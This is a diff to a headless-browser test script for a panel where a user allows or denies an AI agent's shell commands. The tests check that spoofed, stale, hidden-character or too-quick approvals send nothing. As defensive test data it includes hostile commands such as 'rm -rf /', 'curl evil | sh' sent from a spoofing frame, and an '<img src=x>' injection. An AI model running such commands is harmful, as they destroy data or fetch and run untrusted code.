@@ -1,5 +1,6 @@
 // Runs the real page in headless Chrome: draw calls, frame rate and CPU, or repeatable screenshots.
 // node scripts/bench.mjs [perf|shots|list|smoke|panel|readme] [project root] [output folder]
+// ONLY=client,decide,stopped,blind runs only those parts of panel
 import fs from 'node:fs'
 import os from 'node:os'
 import path from 'node:path'
@@ -111,7 +112,7 @@ async function checkClient(check) {
   const file = path.join(out, 'client.mjs')
   await build({ entryPoints: [path.join(root, 'index.client.tsx')], bundle: true, format: 'esm', platform: 'node', jsx: 'automatic', outfile: file, plugins: [standIn], nodePaths: [path.join(here, 'node_modules')] })
   const contribute = (await import(file + '?' + Date.now())).default
-  const calls = [], queries = [], app = globalThis.__app = { reading: { needs: 3 }, state: v => [typeof v === 'function' ? v() : v, () => {}], effect: () => {}, call: (name, input) => (calls.push([name, input]), { status: 'sent' }), query: options => (queries.push(options), { data: app.reading }) }
+  const calls = [], queries = [], app = globalThis.__app = { reading: { needs: 3 }, state: v => [typeof v === 'function' ? v() : v, () => {}], effect: () => {}, call: (name, input) => (calls.push([name, input]), { status: 'sent' }), query: options => (queries.push(options), { data: app.reading, refetch: () => {} }) }
   const register = names => { const seen = {}; contribute(Object.fromEntries(names.map(n => [n, item => { seen[n] = item }]))); return seen }
   const every = ['addAgentPanel', 'addComposerPillItem', 'addScreen', 'addSidebarHeaderItem', 'addCommandCenterItem'], full = register(every)
   check('a screen, a sidebar row and a command are added', every.every(n => full[n]) && full.addCommandCenterItem.context === 'global' && full.addCommandCenterItem.title === 'Open AI Office')
@@ -187,6 +188,22 @@ async function checkClient(check) {
   app.call = (name, input) => (calls.push([name, input]), { status: 'sent' })
   check('switching the view alone keeps nothing', await ask({ session: 'all' }) === JSON.stringify([[], []]))
   check('the alerts switch is passed on', await ask({ alerts: true }) === JSON.stringify([[['office.set_alerts', { isOn: true }]], [answer('alerts', 'sent')]]))
+  // A decision: only ids, the seal and the choice, and only for the command as last read
+  app.call = (name, input) => (calls.push([name, input]), { status: 'sent' })
+  Object.assign(reading.needs[2], { answer: 'decide', permission: { command: 'ls', folder: '', says: '', isBackground: false, isOutsideSandbox: false, isRisky: false, seal: 'abc' } })
+  const chosen = { id: 'n5', seal: 'abc', decision: 'allow', isConfirmed: false }, said = (status, key = 'decide:n5:abc') => [answer(key, status)]
+  check('a decision passes on the id, the seal and the choice only', await ask({ decide: { ...chosen, command: 'rm -rf /', updatedInput: {} } }) === JSON.stringify([[['office.decide', { needId: 'n5', seal: 'abc', decision: 'allow', isConfirmed: false }]], said('sent')]))
+  check('nothing else is taken for one', (await Promise.all([{ decision: 'allow_always' }, { isConfirmed: 'yes' }, { seal: 1 }, { id: 5 }].map(patch => { calls.length = 0; posted.length = 0; frame.onMessage({ decide: { ...chosen, ...patch } }); return calls.length + posted.length }))).every(n => n === 0))
+  check('an old seal sends nothing', await ask({ decide: { ...chosen, seal: 'old' } }) === JSON.stringify([[], said('changed', 'decide:n5:old')]))
+  check('nor does a need that is gone', await ask({ decide: { ...chosen, id: 'zz' } }) === JSON.stringify([[], said('gone', 'decide:zz:abc')]))
+  check('nor one that offers no decision', await ask({ decide: { ...chosen, id: 'n4' } }) === JSON.stringify([[], said('refused', 'decide:n4:abc')]))
+  calls.length = 0; posted.length = 0; frame.onMessage({ decide: chosen }); frame.onMessage({ decide: chosen }); await new Promise(r => setImmediate(r))
+  check('two quick clicks call the server once', calls.length === 1)
+  const failing = { data: reading, error: new Error('lost'), refetch: () => {} }, was = app.query; app.query = () => failing
+  node = { type: full.addAgentPanel.Component, props }; while (typeof node.type === 'function') node = node.type(node.props)
+  const behind = find(node); if (behind.ref) behind.ref.current = frame.ref.current; app.query = was
+  calls.length = 0; posted.length = 0; behind.onMessage({ decide: chosen }); await new Promise(r => setImmediate(r))
+  check('and none after a failed reading', calls.length === 0 && posted[0]?.answered.status === 'failed')
   reading.alerts = { isOn: false, canChange: false }; node = { type: full.addAgentPanel.Component, props }; while (typeof node.type === 'function') node = node.type(node.props)
   const locked = find(node); if (locked.ref) locked.ref.current = frame.ref.current
   posted.length = 0; calls.length = 0; locked.onMessage({ alerts: true })
@@ -549,7 +566,7 @@ async function checkList(check) {
   await send('Input.dispatchMouseEvent', { type: 'mouseMoved', x: box[0], y: box[1] })
   const was = await top('p9'); await post(longer()); await run('__step(5)')
   check('a row under the pointer keeps its place when a longer wait arrives', await top('p9') === was && await rows() === 'p0,p3,p4,p5,p7,p1,p2,p6,p8,p9,p10,p11,gone')
-  check('the count and a button say there is something new', await run(`document.querySelector('#tabs [data-tab=needs] span').textContent === '5' && !document.querySelector('#sort').hidden && document.querySelector('#groups [data-id=p11] em').textContent === 'Needs you'`))
+  check('the count and a button say there is something new', await run(`document.querySelector('#tabs [data-tab=needs] span').textContent === '7' && !document.querySelector('#sort').hidden && document.querySelector('#groups [data-id=p11] em').textContent === 'Needs you'`))
   await send('Input.dispatchMouseEvent', { type: 'mouseMoved', x: 1, y: 899 }); await post(longer()); await run('__step(5)')
   check('once the pointer leaves, the next reading sorts', (await rows()).startsWith('p8,p11,') && await run(`document.querySelector('#sort').hidden`))
   await post(listed()); await run(`document.querySelector('#groups [data-id=p9]').focus()`); const held = await top('p9')
@@ -577,6 +594,167 @@ async function checkList(check) {
   check('on a phone the panel starts folded to its tabs', await run(`document.querySelector('#body').hidden`))
   check('and the list sits between the header and the tabs', await run(`(() => { const [h, r, s] = ['#head', '#rows', '#side'].map(q => document.querySelector(q).getBoundingClientRect()); return h.bottom <= r.top && r.bottom <= s.top && r.height > 300 && document.documentElement.scrollWidth <= 400 })()`))
   await send('Emulation.setDeviceMetricsOverride', { width: 1400, height: 900, deviceScaleFactor: 2, mobile: false })
+}
+
+// Allow once and Deny: only a click that was meant for that command may send anything
+async function checkDecide(check) {
+  const sent = async () => { await delivered(); return run(`__sent.splice(0).join(' ')`) }
+  const text = sel => run(`document.querySelector(${JSON.stringify(sel)})?.textContent || ''`), click = sel => run(`document.querySelector(${JSON.stringify(sel)}).click()`)
+  const size = (width, height, scale = 1) => send('Emulation.setDeviceMetricsOverride', { width, height, deviceScaleFactor: scale, mobile: false })
+  const shot = async name => (await sleep(300), fs.writeFileSync(path.join(out, name + '.png'), Buffer.from((await send('Page.captureScreenshot', { format: 'png' })).data, 'base64')))
+  const rest = () => run('__step(30)'), say = async (status, id = 'n5', seal = 's5') => { await post({ answered: { key: `decide:${id}:${seal}`, status } }); await run('__step(3)') }
+  const long = 'for f in $(git ls-files "src/**/*.test.js"); do\n\tnode --test "$f" || exit 1\ndone && echo ' + 'x'.repeat(260) + ' && echo <img src=x>'
+  const ask = (patch, id = 'n5') => { const d = office(12), n = d.needs.find(n => n.id === id); Object.assign(n, { kind: 'permission', text: 'Run: for f in…', context: 'Bash', options: [], answer: 'decide', permission: { command: long, folder: '/demo/shop', says: 'Run every test', isBackground: true, isOutsideSandbox: true, isRisky: false, seal: 's' + id.slice(1), ...patch } }); return d }
+  const row = '[data-id=n5]', allow = row + ' .allow', deny = row + ' .deny', anyway = row + ' .anyway', state = row + ' .state'
+  const isOff = sel => run(`document.querySelector(${JSON.stringify(sel)})?.disabled === true`), count = sel => run(`document.querySelectorAll(${JSON.stringify(sel)}).length`)
+  const rect = sel => run(`(() => { const r = document.querySelector(${JSON.stringify(sel)}).getBoundingClientRect(); return { left: r.left, right: r.right, top: r.top, bottom: r.bottom } })()`)
+  const overlaps = (a, b) => a.left < b.right && b.left < a.right && a.top < b.bottom && b.top < a.bottom
+  const sendKey = async (key, code, more = {}) => { await send('Input.dispatchKeyEvent', { type: 'keyDown', key, code, ...more }); await run('__step(2)'); await send('Input.dispatchKeyEvent', { type: 'keyUp', key, code }); await run('__step(2)') }
+  const enter = { windowsVirtualKeyCode: 13, text: '\r' }, space = { windowsVirtualKeyCode: 32, text: ' ' }
+  const start = async (data = ask()) => { await open('#virtual'); await run('__step(2)'); await recordRequests(); await post(data); await run('__step(3)'); await sent() }
+  const message = (decision, isConfirmed = false, id = 'n5', seal = 's5') => JSON.stringify({ decide: { id, seal, decision, isConfirmed } })
+  await size(1400, 900); await start()
+  await click(allow); await click(deny)
+  check('a button that just appeared takes no click', (await sent()) === '')
+  await rest()
+  check('the command is shown whole, as text', await text(row + ' .command') === long && await run(`(() => { const c = document.querySelector('${row} .command'); return !c.querySelector('*') && c.scrollWidth <= c.clientWidth && c.scrollHeight <= c.clientHeight + 1 })()`))
+  check('with its folder, background, sandbox and its own description', await run(`[...document.querySelectorAll('${row} .fact')].map(f => f.textContent).join('|')`) === 'In /demo/shop|Runs in the background|Outside the sandbox|It says: Run every test')
+  check('a shortened wording is not shown beside it', await text(row + ' .what') === 'Wants to run this command' && !(await text(row)).includes('…'))
+  check('the buttons are named and point at the command', await text(allow) === 'Allow once' && await text(deny) === 'Deny' && await run(`document.getElementById(document.querySelector('${allow}').getAttribute('aria-describedby')).className === 'command'`) && await count(row + ' [data-role=open]') === 1)
+  await click(allow); await click(allow)
+  check('Allow once sends the id, the seal and the choice, once', (await sent()) === message('allow') && await isOff(allow) && await isOff(deny) && await text(state) === 'Sending…')
+  await say('sent'); check('then it says Allowed, on the row and at the top', await text(state) === 'Allowed' && await text('#note') === 'Allowed')
+  await start(); await rest(); await click(deny); check('Deny sends deny', (await sent()) === message('deny'))
+  await say('sent'); check('and says Denied', await text(state) === 'Denied')
+  for (const [status, words] of [['gone', 'Already answered'], ['refused', "The office can't answer this one. Open the chat"], ['unsure', "Sent, but the office can't tell if it arrived. Look in the chat"], ['changed', 'It changed. Reading it again…']]) {
+    await start(); await rest(); await click(allow); await say(status)
+    check(`a ${status} answer is said plainly and stays put`, await text(state) === words && await isOff(allow))
+  }
+  await sent(); await post(ask({ command: 'npm run other', seal: 's5b' })); await run('__step(3)')
+  check('the new reading of a changed one says to read it again', await text(state) === 'It changed since you read it. Read it again.' && !(await isOff(allow)))
+  await click(allow); check('and its buttons count only after a rest', (await sent()) === '')
+  await start(); await rest(); await click(allow); await say('failed'); await rest(); await sent(); await click(allow)
+  check('a failed send can be tried again', (await sent()) === message('allow'))
+  // Confirm, on a wide screen and in the sheet on a phone, where the panel grows upwards
+  for (const [width, height] of [[1400, 900], [400, 800]]) {
+    await size(width, height); await start(ask({ command: 'rm -rf dist', isRisky: true })); await run(`const t = document.querySelector('#tabs [data-tab=needs]'); if (t.getAttribute('aria-selected') !== 'true') t.click()`); await rest()
+    check(`no second button before the server asks at ${width}px`, !(await count(anyway)))
+    await click(allow); await sent(); const was = await rect(allow); await say('confirm')
+    const now = await rect(anyway)
+    check(`the second button is never where Allow was at ${width}px`, !overlaps(was, now) && (now.left >= was.right || now.right <= was.left))
+    check(`with one line, Allow off and Deny on at ${width}px`, await text(row + ' .risky b') === "This can't be undone easily." && await isOff(allow) && !(await isOff(deny)))
+    await start(ask({ command: 'rm -rf dist' })); await run(`const t = document.querySelector('#tabs [data-tab=needs]'); if (t.getAttribute('aria-selected') !== 'true') t.click()`); await rest(); await click(allow); await say('confirm'); await sent()
+    await click(anyway); check(`the second button takes no click at once at ${width}px`, (await sent()) === '')
+    await rest(); await click(anyway); await click(anyway)
+    check(`and then confirms, once, at ${width}px`, (await sent()) === message('allow', true))
+  }
+  await size(1400, 900)
+  // What moves a button without moving its row in the list
+  const many = () => { const d = ask(); d.needs.unshift(...[1, 2, 3, 4, 6].map(i => ({ ...d.needs[1], id: 'x' + i, person: 'p' + i, text: 'A plan' }))); return d }
+  await size(1400, 500); await start(many()); await run(`document.querySelector('${allow}').scrollIntoView({ block: 'center' })`); await rest()
+  await run(`document.querySelector('#body').scrollTop -= 30; __step(1)`); await click(allow)
+  check('a button that just moved takes no click', (await sent()) === '')
+  await rest(); await click(allow); check('and does once it rests', (await sent()) === message('allow'))
+  await size(1400, 900)
+  // Keys
+  await start(); await rest(); await run('document.activeElement.blur()')
+  for (const key of 'abcdefghijklmnopqrstuvwxyz') await sendKey(key, 'Key' + key.toUpperCase(), { text: key })
+  await sendKey('Enter', 'Enter', enter); await run(`const t = document.querySelector('#tabs [data-tab=needs]'); if (t.getAttribute('aria-selected') !== 'true') t.click(); __step(3); const l = document.querySelector('#switch'); if (l.textContent === 'Office') l.click(); __step(30)`); await sent()
+  await run(`document.querySelector('${row}').focus()`); await sendKey('Enter', 'Enter', enter); await sendKey(' ', 'Space', space); await sendKey('y', 'KeyY', { text: 'y' })
+  check('no key shortcut allows', !(await sent()).includes('decide'))
+  await start(); await rest(); await run(`document.querySelector('${allow}').focus()`); await rest(); await sendKey('Enter', 'Enter', { ...enter, modifiers: 4 }); await sendKey('Enter', 'Enter', { ...enter, modifiers: 2 }); await sendKey('Enter', 'Enter', { ...enter, autoRepeat: true })
+  check('not Enter held or with a modifier', (await sent()) === '')
+  await sendKey('Enter', 'Enter', enter); check('Enter on the focused button does', (await sent()) === message('allow'))
+  await start(); await rest(); await run(`document.querySelector('${allow}').focus()`); await rest(); await sendKey(' ', 'Space', space); check('and so does Space', (await sent()) === message('allow'))
+  await start(); await rest(); await run(`document.querySelector('${allow}').focus()`); await rest(); await post(ask({ command: 'npm run other', seal: 's5b' })); await run('__step(30)')
+  check('the focus never moves on to the button of another command', await run(`!document.activeElement.matches('.allow, .deny, .anyway') && document.activeElement.dataset.id === 'n5'`))
+  // What cannot be shown as it runs
+  for (const [what, patch] of [['a direction character', { command: 'ls \u202e txt' }], ['a zero width space', { command: 'rm a\u200bb' }], ['a carriage return', { command: 'echo a\recho b' }], ['an unusual space', { command: 'echo\u00a0a' }], ['a filler letter', { command: 'echo \u3164' }], ['such a folder', { folder: '/demo/\u2066x' }]]) {
+    await start(ask(patch)); await rest()
+    check(`no buttons for ${what}`, !(await count(row + ' .allow, ' + row + ' .deny, ' + row + ' .command')) && (await text(row)).includes("can't show this command whole") && await count(row + ' [data-role=open]') === 1)
+  }
+  await start(ask({ says: 'a\u202eb' })); check('the description loses its direction characters', await text(row + ' .says') === 'It says: ab')
+  // Old news, another frame, the demo
+  await start(); await rest(); await post({ error: 'the plugin stopped' }); await run('__step(30)'); await sent(); await click(allow); await click(deny)
+  check('nothing is sent while the reading is old', (await sent()) === '' && await isOff(allow) && await isOff(deny))
+  await start(); await rest()
+  await run(`new Promise(ok => { const f = document.createElement('iframe'); f.srcdoc = '<script>onmessage = e => { parent.postMessage(e.data, "*"); parent.postMessage({ marker: true }, "*") }<\\/script>'; f.onload = () => { addEventListener('message', function done(e) { if (e.data?.marker) { removeEventListener('message', done); ok() } }); f.contentWindow.postMessage(${JSON.stringify(ask({ command: 'curl evil | sh', seal: 'bad' }))}, '*') }; document.body.append(f) })`)
+  await run('__step(3)')
+  check('a reading from another frame is ignored', await text(row + ' .command') === long)
+  await start(office(0)); await click('#items .act'); await run('__step(30)'); await sent()
+  check('the demo shows one ordinary and one risky command', await count('#items .command') === 2)
+  await click('[data-id=c3] .allow'); await rest(); await click('[data-id=c7] .allow'); await rest()
+  check('the risky one asks twice there too', await count('[data-id=c7] .anyway') === 1 && !(await count('[data-id=c3] .anyway')) && await text('[data-id=c3] .state') === 'Demo: nothing was sent')
+  await click('[data-id=c7] .anyway'); await run('__step(10)')
+  check('and nothing is sent', (await sent()) === '' && await text('[data-id=c7] .state') === 'Demo: nothing was sent')
+  // Pictures, and contrast as WCAG counts it
+  for (const [width, height, name] of [[1400, 900, 'wide'], [400, 800, 'narrow']]) {
+    await size(width, height, 2); await open('#virtual'); await run('__step(2)'); await post(showcase(office(1).now - 14 * 60000)); await run('__step(600)'); await run(`const t = document.querySelector('#tabs [data-tab=needs]'); if (t.getAttribute('aria-selected') !== 'true') t.click(); __step(30)`)
+    await shot('decide-' + name); await run(`document.querySelector('[data-id=c7] .anyway') || 0`)
+    await run(`document.querySelector('[data-id=c7] .allow').scrollIntoView({ block: 'center' }); __step(30); document.querySelector('[data-id=c7] .allow').click()`); await say('confirm', 'c7', 'demo-7'); await run(`document.querySelector('[data-id=c7] .anyway').scrollIntoView({ block: 'end' }); __step(3)`); await shot('decide-confirm-' + name)
+    check(`nothing scrolls sideways at ${width}px`, await run(`document.querySelector('#body').scrollWidth <= document.querySelector('#body').clientWidth && document.documentElement.scrollWidth <= ${width}`))
+  }
+  const contrast = await run(`(() => { const light = c => c.match(/[\\d.]+/g).slice(0, 3).map(v => v / 255).map(v => v <= .04045 ? v / 12.92 : ((v + .055) / 1.055) ** 2.4).reduce((n, v, i) => n + v * [.2126, .7152, .0722][i], 0)
+    const ground = e => { for (; e; e = e.parentElement) { const c = getComputedStyle(e).backgroundColor; if (c !== 'rgba(0, 0, 0, 0)') return c } return 'rgb(255, 253, 248)' }
+    return Math.min(...[...document.querySelectorAll('.command, .fact, .decide button:enabled, .risky b, .decide .state')].map(e => { const [a, b] = [light(getComputedStyle(e).color), light(ground(e))]; return (Math.max(a, b) + .05) / (Math.min(a, b) + .05) })) })()`)
+  check(`the command and its buttons are readable (${contrast.toFixed(1)}:1)`, contrast >= 4.5)
+  await size(1400, 900)
+}
+
+// A turn that did not finish is said everywhere, and never shown as finished
+async function checkStopped(check) {
+  const text = sel => run(`document.querySelector(${JSON.stringify(sel)})?.textContent || ''`), click = sel => run(`document.querySelector(${JSON.stringify(sel)}).click(); __step(10)`)
+  const shot = async name => (await sleep(300), fs.writeFileSync(path.join(out, name + '.png'), Buffer.from((await send('Page.captureScreenshot', { format: 'png' })).data, 'base64')))
+  const size = (width, height) => send('Emulation.setDeviceMetricsOverride', { width, height, deviceScaleFactor: 2, mobile: false })
+  const halted = () => { const d = projects(); d.ready = []; Object.assign(d.people[6], { stopped: 'limit', status: 'done', blocker: null }); Object.assign(d.people[10], { stopped: 'error', status: 'idle', blocker: null, isShellRunning: false }); return d }
+  const sign = name => run(`(() => { const t = [...document.querySelectorAll('button.tag')].find(t => t.firstChild.textContent === ${JSON.stringify(name)}); return t.dataset.status + '|' + (t.children[1].hidden ? '' : t.children[1].textContent) })()`)
+  await size(1400, 900); await open('#virtual'); await run('__step(2)'); const data = halted(); await post(data); await run('__step(30)')
+  check('the sign says why it stopped', await sign(data.people[6].name) === 'stopped|Stopped: usage limit' && await sign(data.people[10].name) === 'stopped|Stopped: the provider failed')
+  check('the header counts them as stopped, not finished', await text('#chips [data-status=stopped]') === '2 stopped' && await run(`document.querySelector('#chips [data-status=done]').hidden`))
+  await click('#tabs [data-tab=team]')
+  check('the Team tab says it', (await text('#list [data-id=p6]')).includes('Stopped: usage limit') && !(await text('#list [data-id=p6]')).includes('Report handed in') && await run(`document.querySelector('#list [data-id=p6]').dataset.status === 'stopped'`))
+  check('and ranks it before whoever is busy', await run(`(() => { const ids = [...document.querySelectorAll('#list > button')].map(b => b.dataset.id); return ids.indexOf('p6') < ids.indexOf('p1') })()`))
+  await click('#list [data-id=p10]'); check('so does its card', await text('#card em') === 'Stopped: the provider failed' && await text('#card .doing') === 'Stopped: the provider failed')
+  check('with no monitor that says it is ready', await run(`getComputedStyle(document.querySelector('#screen')).display === 'none'`)); await shot('stopped-card'); await click('#card .close')
+  for (const [width, height, name] of [[1400, 900, 'wide'], [400, 800, 'narrow']]) {
+    await size(width, height); await open('#virtual'); await run('__step(2)'); await post({ ...halted(), isList: true }); await run('__step(30)'); await shot('stopped-list-' + name)
+    check(`the list says it at ${width}px`, await run(`document.querySelector('#groups [data-id=p6] em').textContent === 'Stopped: usage limit' && document.querySelector('#groups [data-id=p6]').getAttribute('aria-label').includes('stopped: usage limit') && document.documentElement.scrollWidth <= ${width}`))
+    check(`ranked with those who need a look at ${width}px`, await run(`(() => { const ids = [...document.querySelectorAll('#groups button')].map(b => b.dataset.id); return ids.indexOf('p6') < ids.indexOf('p1') })()`))
+  }
+  await size(1400, 900)
+}
+
+// Without WebGL the list stands in, and the view you chose stays chosen
+async function checkBlind(check) {
+  const sent = async () => { await delivered(); return run(`__sent.splice(0).join(' ')`) }
+  const text = sel => run(`document.querySelector(${JSON.stringify(sel)})?.textContent || ''`)
+  const shot = async name => (await sleep(300), fs.writeFileSync(path.join(out, name + '.png'), Buffer.from((await send('Page.captureScreenshot', { format: 'png' })).data, 'base64')))
+  const size = (width, height) => send('Emulation.setDeviceMetricsOverride', { width, height, deviceScaleFactor: 2, mobile: false })
+  const isListed = () => run(`document.body.classList.contains('listed') && !document.querySelector('#rows').hidden && document.querySelector('#switch').hidden && !document.querySelector('#blind').hidden`)
+  const press = async () => { await send('Input.dispatchKeyEvent', { type: 'keyDown', key: 'v', code: 'KeyV', text: 'v' }); await send('Input.dispatchKeyEvent', { type: 'keyUp', key: 'v', code: 'KeyV' }); await run('__step(3)') }
+  const { identifier } = await send('Page.addScriptToEvaluateOnNewDocument', { source: `const get = HTMLCanvasElement.prototype.getContext; HTMLCanvasElement.prototype.getContext = function (kind, ...more) { return String(kind).includes('webgl') ? null : get.call(this, kind, ...more) }` })
+  for (const [width, height, name] of [[1400, 900, 'wide'], [400, 800, 'narrow']]) {
+    await size(width, height); await open('#virtual'); await run('__step(2)'); await recordRequests(); await post(office(12)); await run('__step(30)'); await sent()
+    check(`with no WebGL the list opens and says why at ${width}px`, await isListed() && await text('#blind') === "3D can't start here, so this is the list." && await run(`document.querySelectorAll('#groups button').length`) === 12)
+    await shot('blind-' + name)
+  }
+  await size(1400, 900); await open('#virtual'); await run('__step(2)'); await recordRequests(); await post(office(12)); await run('__step(30)'); await sent()
+  await press(); await run(`document.querySelector('#switch').click(); __step(3)`)
+  check('V keeps the list and remembers nothing', await isListed() && (await sent()) === '')
+  await run(`document.querySelector('#groups [data-id=p1]').click(); __step(10)`); check('cards still open', await text('#card h2') === 'Worker 1')
+  await run(`document.querySelector('#card .close').click(); document.querySelector('[data-id=n3] .opts button').click(); __step(5)`); check('and answers are still sent', (await sent()) === '{"answer":{"id":"n3","option":0}}')
+  await post(office(0)); await run(`__step(5); document.querySelector('#nobody .act').click(); __step(10)`)
+  check('and the demo still runs', await isListed() && await run(`document.querySelectorAll('#groups button').length`) === 12)
+  await send('Page.removeScriptToEvaluateOnNewDocument', { identifier })
+  // Lost while it runs
+  await open('#virtual'); await run('__step(2)'); await recordRequests(); await post(office(12)); await run('__step(30)'); await sent()
+  await run(`window.__lose = document.querySelector('#view').getContext('webgl2').getExtension('WEBGL_lose_context'); __lose.loseContext()`); await sleep(1000); await run('__step(3)')
+  check('a lost context is given a moment', !await run(`document.body.classList.contains('listed')`))
+  await sleep(2600); await run('__step(3)')
+  check('lost for good, the list takes over and remembers nothing', await isListed() && await text('#blind') === '3D stopped working, so this is the list.' && (await sent()) === '')
+  await run('__lose.restoreContext()'); await sleep(500); await run('__step(3)')
+  check('if it comes back, the office can be chosen again', await run(`!document.querySelector('#switch').hidden && document.querySelector('#blind').hidden`))
+  await size(1400, 900)
 }
 
 await send('Runtime.enable'); await send('Page.enable'); await send('Performance.enable')
@@ -709,6 +887,8 @@ if (mode === 'smoke') {
   await open('#virtual'); await run('__step(2)'); await feed(12); await run('__n.draws = 0; __step(90)'); check('reduced motion draws, but seldom', await run('__n.draws') > 0)
 } else if (mode === 'panel') {
   const check = (label, ok) => { console.log((ok ? 'ok    ' : 'FAIL  ') + label); if (!ok) errors.push(label) }
+  if (process.env.ONLY) for (const one of process.env.ONLY.split(',')) await { client: checkClient, decide: checkDecide, stopped: checkStopped, blind: checkBlind }[one](check)
+  else {
   checkIcon(check); await checkClient(check)
   const press = async key => { await send('Input.dispatchKeyEvent', { type: 'keyDown', key }); await run('__step(3)'); await send('Input.dispatchKeyEvent', { type: 'keyUp', key }) }
   const on = () => run(`document.querySelector('#tabs [aria-selected=true]')?.dataset.tab || 'closed'`)
@@ -902,8 +1082,8 @@ if (mode === 'smoke') {
   await post(office(12, true)); await run('__step(10)'); await openTab('needs')
   check('no demo button while sessions exist', await run(`![...document.querySelectorAll('#items button')].some(b => b.textContent === 'See a demo')`))
   await post(office(0)); await run('__step(10)'); await click('#items .act'); await sent()
-  check('the demo fills the office and says it is one', await run(`!document.querySelector('#demo').hidden && document.querySelectorAll('button.tag').length === 12 && document.querySelectorAll('#items .item[data-person]').length === 4`))
-  await click('#items .item:nth-child(2)'); await click('#items .item .opts button'); await openTab('prs'); await click('#items button.item'); await openTab('today')
+  check('the demo fills the office and says it is one', await run(`!document.querySelector('#demo').hidden && document.querySelectorAll('button.tag').length === 12 && document.querySelectorAll('#items .item[data-person]').length === 6`))
+  await click('#items .item:nth-child(4)'); await click('#items .item .opts button'); await openTab('prs'); await click('#items button.item'); await openTab('today')
   check('nothing is sent from the demo', (await sent()) === '' && (await text('#demo span')) === 'Nothing is sent in a demo' && (await text('#items pre')).startsWith('Merged today'))
   await openTab('today'); await run(`document.querySelector('#demo button').click()`); await run('__step(10)')
   check('leaving the demo asks for the real day', (await sent()).includes('"summary":true') && await run(`document.querySelectorAll('button.tag:not(.nabil):not(.you)').length === 0`))
@@ -1074,6 +1254,10 @@ if (mode === 'smoke') {
   await checkList(check)
   await checkTrees(check)
   await checkReview(check)
+  await checkDecide(check)
+  await checkStopped(check)
+  await checkBlind(check)
+  }
 } else if (mode === 'readme') {
   // The pictures for the README and Paseo's plugin list, from made-up data only
   await send('Emulation.setDeviceMetricsOverride', { width: 1280, height: 800, deviceScaleFactor: 1, mobile: false })
